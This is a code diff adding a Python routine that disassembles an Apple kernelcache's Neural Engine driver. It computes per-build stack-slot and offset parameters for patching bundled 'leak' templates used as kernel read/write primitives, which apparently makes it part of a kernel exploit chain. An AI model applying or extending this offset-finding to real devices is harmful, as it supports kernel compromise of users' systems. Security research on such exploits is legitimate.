@@ -2413,6 +2413,277 @@ def probe_slide_pin(k: Kernel) -> dict[str, Any] | None:
     return best
 
 
+ANE_TEMPLATE_SCHEMA = 1
+ANE_TEMPLATE_KIND = "ane_f2_slot_map"
+
+# Fixed file offsets inside lara's bundled templates (f2leak_tpl.hwx / leak23.hwx).
+ANE_TEMPLATE_PATCH_OFFSETS = {
+    "read": {
+        "p_x21_lo": 0x4184,
+        "p_x21_hi": 0x42B8,
+        "p_x20_add": 0x43EC,
+        "p_x28_add": 0x4520,
+        "v64_lo": 0x41BC,
+        "v64_hi": 0x42F0,
+        "delta20": 0x4440,
+        "delta28": 0x4574,
+    },
+    "write": {
+        "p_x20_lo": 0x4184,
+        "p_x20_hi": 0x42B8,
+        "p_x21_lo": 0x43EC,
+        "p_x21_hi": 0x4520,
+        "p_x28_add": 0x4654,
+        "p_x20_add": 0x4788,
+        "x20_lo_value": 0x41BC,
+        "x20_lo_zero": 0x41D8,
+        "x20_hi_value": 0x42F0,
+        "x20_hi_zero": 0x430C,
+        "x21_lo_value": 0x4424,
+        "x21_lo_zero": 0x4440,
+        "x21_hi_value": 0x4558,
+        "x21_hi_zero": 0x4574,
+        "x28_add_zero": 0x468C,
+        "x28_add_value": 0x46A8,
+        "x20_add_zero": 0x47C0,
+        "x20_add_zero2": 0x47DC,
+    },
+}
+
+
+def _ane_parse_prologue(insns: list[Any]) -> tuple[int, dict[str, int]]:
+    frame = 0
+    saved: dict[str, int] = {}
+    seen_frame = False
+    for ins in insns[:20]:
+        t = f"{ins.mnemonic} {ins.op_str}"
+        m = re.fullmatch(r"stp (x\d+), (x\d+), \[sp, #(-?0x[0-9a-f]+|-?\d+)\](!?)", t)
+        if m:
+            r1, r2, imm, pre = m.group(1), m.group(2), int(m.group(3), 0), m.group(4)
+            if pre == "!":
+                frame += -imm
+            else:
+                saved[r1] = imm
+                saved[r2] = imm + 8
+            continue
+        m = re.fullmatch(r"sub sp, sp, #(0x[0-9a-f]+|\d+)", t)
+        if m:
+            frame += int(m.group(1), 0)
+            seen_frame = True
+            continue
+        if ins.mnemonic in ("bti", "pacibsp") or t.startswith("add x29, sp"):
+            continue
+        if seen_frame:
+            break
+    return frame, saved
+
+
+def probe_ane_template(k: Kernel, offsets: dict[str, int]) -> dict[str, Any] | None:
+    """Derive per-build ANE F2 template slot/delta parameters from the ANE kext.
+
+    Finds the ANE_DoProgramCreate success-path pair
+    `str x21,[x20]; str x21,[x28,#store_offset]`, reconstructs the caller
+    frame chain (populateAllIOBinds -> populateBufferBinds -> programLoad ->
+    ANE_CompleteProgramCreate) to compute the F2-B stack-slot indices for
+    x20/x21/x28 and the A-add slots, and reads the sel0 read-path resource/
+    pointer offsets to compute the kread delta28.
+    """
+    helper = offsets.get("ane_helper")
+    consumer = offsets.get("ane_consumer")
+    allbinds = offsets.get("ane_immediate_caller")
+    if not (isinstance(helper, int) and isinstance(consumer, int) and isinstance(allbinds, int)):
+        return None
+
+    def dis(te: Segment, va: int, n: int) -> list[Any]:
+        if not (te.vmaddr <= va < te.vmaddr + te.vmsize):
+            return []
+        off = te.fileoff + (va - te.vmaddr)
+        return list(k.md.disasm(k.blob[off:off + n], va))
+
+    def find_func_start(te: Segment, words: list[int], addr: int) -> int | None:
+        i = (addr - te.vmaddr) // 4
+        for j in range(i - 1, max(0, i - 0x3000 // 4), -1):
+            if words[j] == 0xD503245F and j + 1 < len(words) and words[j + 1] == 0xD503237F:
+                return te.vmaddr + j * 4
+        return None
+
+    def bl_targets(te: Segment, words: list[int], fs: int, end: int) -> dict[int, int]:
+        out: dict[int, int] = {}
+        a = max(0, (fs - te.vmaddr) // 4)
+        b = min(len(words), (end - te.vmaddr) // 4)
+        for i in range(a, b):
+            x = words[i]
+            if (x & 0xFC000000) == 0x94000000:
+                imm = x & 0x03FFFFFF
+                if imm & (1 << 25):
+                    imm -= 1 << 26
+                tgt = te.vmaddr + i * 4 + (imm << 2)
+                out[tgt] = out.get(tgt, 0) + 1
+        return out
+
+    def callers_of(te: Segment, words: list[int], target: int) -> list[int]:
+        out = []
+        for i, x in enumerate(words):
+            if (x & 0xFC000000) == 0x94000000:
+                imm = x & 0x03FFFFFF
+                if imm & (1 << 25):
+                    imm -= 1 << 26
+                if te.vmaddr + i * 4 + (imm << 2) == target:
+                    out.append(te.vmaddr + i * 4)
+        return out
+
+    for name in sorted(k.images):
+        if not re.fullmatch(r"com\.apple\.driver\.AppleH\d+ANEInterface", name):
+            continue
+        ane = k.images[name]
+        te = next((s for s in ane.segments if s.name == "__TEXT_EXEC" and s.filesize >= 4), None)
+        if te is None:
+            continue
+        code = k.blob[te.fileoff:te.fileoff + te.filesize]
+        words = [struct.unpack_from("<I", code, i)[0] for i in range(0, len(code) - 3, 4)]
+        pair = None
+        for i in range(len(words) - 1):
+            if words[i] == 0xF9000295 and (words[i + 1] & 0xFFC003FF) == 0xF9000395:
+                pair = (te.vmaddr + i * 4, ((words[i + 1] >> 10) & 0xFFF) * 8)
+                break
+        if pair is None:
+            continue
+        store_pc, store_offset = pair
+        do_fs = find_func_start(te, words, store_pc)
+        if do_fs is None:
+            continue
+        comp = None
+        for tgt, count in bl_targets(te, words, do_fs, store_pc + 0x20).items():
+            if count < 2 or not (te.vmaddr <= tgt < te.vmaddr + te.vmsize):
+                continue
+            fr, saved = _ane_parse_prologue(dis(te, tgt, 0x40))
+            if "x20" in saved and "x21" in saved and fr == 0xE0:
+                comp = (tgt, fr, saved)
+                break
+        if comp is None:
+            continue
+        comp_sites = callers_of(te, words, consumer)
+        load_fs = None
+        load_fr = load_saved = None
+        for site in comp_sites:
+            fs = find_func_start(te, words, site)
+            if fs is None:
+                continue
+            fr, saved = _ane_parse_prologue(dis(te, fs, 0x40))
+            if "x28" in saved:
+                load_fs, load_fr, load_saved = fs, fr, saved
+                break
+        if load_fs is None or load_saved is None:
+            continue
+        all_fr, _ = _ane_parse_prologue(dis(te, allbinds, 0x40))
+        buf_fr, _ = _ane_parse_prologue(dis(te, consumer, 0x40))
+        x2_offs = []
+        for site in callers_of(te, words, helper):
+            for ins in dis(te, site - 0x30, 0x30):
+                if ins.address < site and ins.mnemonic == "add" and ins.op_str.startswith("x2, sp, #"):
+                    x2_offs.append(int(ins.op_str.split("#", 1)[1], 0))
+        if not x2_offs:
+            continue
+        x2_off = x2_offs[0]
+        a_e = b_e = None
+        h_ins = dis(te, helper, 0x100)
+        for idx, ins in enumerate(h_ins):
+            m = re.fullmatch(r"str xzr, \[x12, #(0x[0-9a-f]+|\d+)\]!", f"{ins.mnemonic} {ins.op_str}")
+            if not m:
+                continue
+            a_e = int(m.group(1), 0)
+            for ins2 in h_ins[idx + 1:idx + 8]:
+                m2 = re.fullmatch(r"str xzr, \[x13, #(0x[0-9a-f]+|\d+)\]!", f"{ins2.mnemonic} {ins2.op_str}")
+                if m2:
+                    b_e = a_e + int(m2.group(1), 0)
+                    break
+            if b_e is not None:
+                break
+        if a_e is None or b_e is None:
+            continue
+        read_ins = None
+        for i in range(len(words) - 1):
+            if words[i] == 0x8B090100 and words[i + 1] == 0xD65F03C0:
+                read_ins = dis(te, te.vmaddr + i * 4 - 0x70, 0x80)
+                break
+        res_off = ptr_off = final_off = None
+        if read_ins:
+            for idx, ins in enumerate(read_ins):
+                m = re.fullmatch(r"ldr x9, \[x8, #(0x[0-9a-f]+|\d+)\]", f"{ins.mnemonic} {ins.op_str}")
+                if m and idx + 2 < len(read_ins):
+                    m2 = re.fullmatch(r"ldr x9, \[x9, #(0x[0-9a-f]+|\d+)\]", f"{read_ins[idx + 2].mnemonic} {read_ins[idx + 2].op_str}")
+                    if m2:
+                        res_off = int(m.group(1), 0)
+                        ptr_off = int(m2.group(1), 0)
+                        break
+            for ins in read_ins:
+                m = re.fullmatch(r"ldr x8, \[x8, #(0x[0-9a-f]+|\d+)\]", f"{ins.mnemonic} {ins.op_str}")
+                if m:
+                    final_off = int(m.group(1), 0)
+        if res_off is None or ptr_off is None:
+            continue
+        s_load = all_fr + buf_fr
+        s_comp = s_load + load_fr
+        b_base = x2_off + b_e
+        a_base = x2_off + a_e
+        rel = {
+            "x28_lo": s_load + load_saved["x28"],
+            "x20_lo": s_comp + comp[2]["x20"],
+            "x21_lo": s_comp + comp[2]["x21"],
+        }
+        if any((v - b_base) % 4 for v in rel.values()):
+            continue
+        slots = {
+            "x20_lo": (rel["x20_lo"] - b_base) // 4,
+            "x20_hi": (rel["x20_lo"] - b_base) // 4 + 1,
+            "x21_lo": (rel["x21_lo"] - b_base) // 4,
+            "x21_hi": (rel["x21_lo"] - b_base) // 4 + 1,
+            "x28_lo": (rel["x28_lo"] - b_base) // 4,
+            "x28_hi": (rel["x28_lo"] - b_base) // 4 + 1,
+            "x20_add": (rel["x20_lo"] - a_base) // 4,
+            "x28_add": (rel["x28_lo"] - a_base) // 4,
+        }
+        delta28 = (res_off - store_offset) & 0xFFFFFFFF
+        return {
+            "schema": ANE_TEMPLATE_SCHEMA,
+            "kind": ANE_TEMPLATE_KIND,
+            "source": {
+                "bundle_id": name,
+                "text_exec_vmaddr": te.vmaddr,
+                "text_exec_size": te.vmsize,
+                "do_program_create": do_fs,
+                "complete_program_create": comp[0],
+                "program_load": load_fs,
+            },
+            "store": {
+                "pc1": store_pc,
+                "pc2": store_pc + 4,
+                "offset": store_offset,
+            },
+            "slots": slots,
+            "read": {
+                "resource_offset": res_off,
+                "pointer_offset": ptr_off,
+                "final_offset": final_off,
+                "v_sub": ptr_off,
+                "delta20": 0x08,
+                "delta28": delta28,
+            },
+            "benign": {
+                "v64_low": 1,
+                "v64_high": 1,
+                "delta20": 0xB0,
+                "delta28": 8,
+            },
+            "write": {
+                "delta28": 0x18,
+                "delta20": 0,
+            },
+            "patch_offsets": ANE_TEMPLATE_PATCH_OFFSETS,
+        }
+    return None
+
+
 def extract(blob: bytes, symbols: dict[str, int] | None = None, kext_meta: list[dict] | None = None) -> dict[str, Any]:
     k = Kernel(blob)
     symbols = symbols or {}
